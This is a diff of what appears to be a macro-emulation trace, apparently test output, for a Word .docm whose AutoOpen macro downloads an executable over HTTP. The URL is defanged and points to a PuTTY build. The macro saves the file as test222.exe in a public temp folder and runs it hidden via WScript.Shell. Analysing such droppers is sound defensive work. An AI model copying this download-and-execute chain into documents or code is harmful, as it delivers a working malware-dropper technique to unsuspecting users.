@@ -1,7 +1,7 @@
 == Unified Trace ==
 DOC:document                                     , Load              , opened Word macro-enabled document (.docm); container: OPC/OOXML ZIP package
 DOC:document                                     , RuntimeWarning    , VBA project 1 selected P-code execution because source/P-code mismatch or protected source without a standard auto-entrypoint was detected
-DOC:document                                     , EmulationFlow     , VBA P-code flow: exact; entrypoints: ThisDocument::AutoOpen, ThisDocument::Workbook_Open
+DOC:document                                     , EmulationFlow     , VBA P-code flow: exact; entrypoint: ThisDocument::AutoOpen
 VBA-PCode:ThisDocument:29::AutoOpen              , CallEvaluation    , DownloadAndExecute()
 VBA-PCode:ThisDocument:7::DownloadAndExecute     , EnvEmulation      , Environ("TMP") -> "C:\\Users\\Public\\Temp"
 VBA-PCode:ThisDocument:9::DownloadAndExecute     , FullEvaluation    , WinHttpReq -> CreateObject("MSXML2.ServerXMLHTTP")
@@ -13,18 +13,6 @@ VBA-PCode:ThisDocument:16::DownloadAndExecute    , FullEvaluation    , oStream -
 VBA-PCode:ThisDocument:17::DownloadAndExecute    , HostAction        , oStream[ADODB.Stream].Open
 VBA-PCode:ThisDocument:19::DownloadAndExecute    , HostAction        , oStream[ADODB.Stream].Write(WinHttpReq.ResponseBody)
 VBA-PCode:ThisDocument:20::DownloadAndExecute    , StringValue       , downloadPath -> "C:\\Users\\Public\\Temp\\test222[.]exe"
-VBA-PCode:ThisDocument:20::DownloadAndExecute    , HostAction        , oStream[ADODB.Stream].SaveToFile("C:\\Users\\Public\\Temp\\test222[.]exe", 2)
-VBA-PCode:ThisDocument:21::DownloadAndExecute    , HostAction        , oStream[ADODB.Stream].Close
-VBA-PCode:ThisDocument:22::DownloadAndExecute    , HostAction        , CreateObject("WScript.Shell").Run("C:\\Users\\Public\\Temp\\test222[.]exe", 0)
-VBA-PCode:ThisDocument:32::Workbook_Open         , CallEvaluation    , DownloadAndExecute()
-VBA-PCode:ThisDocument:7::DownloadAndExecute     , EnvEmulation      , Environ("TMP") -> "C:\\Users\\Public\\Temp"
-VBA-PCode:ThisDocument:9::DownloadAndExecute     , FullEvaluation    , WinHttpReq -> CreateObject("MSXML2.ServerXMLHTTP")
-VBA-PCode:ThisDocument:11::DownloadAndExecute    , HostAction        , WinHttpReq[MSXML2.ServerXMLHTTP].Open("GET", "hxxps[:]//the[.]earth[.]li/~sgtatham/putty/latest/w32/putty[.]exe", 0)
-VBA-PCode:ThisDocument:12::DownloadAndExecute    , HostAction        , WinHttpReq[MSXML2.ServerXMLHTTP].setRequestHeader("User-Agent", "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.0)")
-VBA-PCode:ThisDocument:13::DownloadAndExecute    , HostAction        , WinHttpReq[MSXML2.ServerXMLHTTP].Send
-VBA-PCode:ThisDocument:16::DownloadAndExecute    , FullEvaluation    , oStream -> CreateObject("ADODB.Stream")
-VBA-PCode:ThisDocument:17::DownloadAndExecute    , HostAction        , oStream[ADODB.Stream].Open
-VBA-PCode:ThisDocument:19::DownloadAndExecute    , HostAction        , oStream[ADODB.Stream].Write(WinHttpReq.ResponseBody)
 VBA-PCode:ThisDocument:20::DownloadAndExecute    , HostAction        , oStream[ADODB.Stream].SaveToFile("C:\\Users\\Public\\Temp\\test222[.]exe", 2)
 VBA-PCode:ThisDocument:21::DownloadAndExecute    , HostAction        , oStream[ADODB.Stream].Close
 VBA-PCode:ThisDocument:22::DownloadAndExecute    , HostAction        , CreateObject("WScript.Shell").Run("C:\\Users\\Public\\Temp\\test222[.]exe", 0)
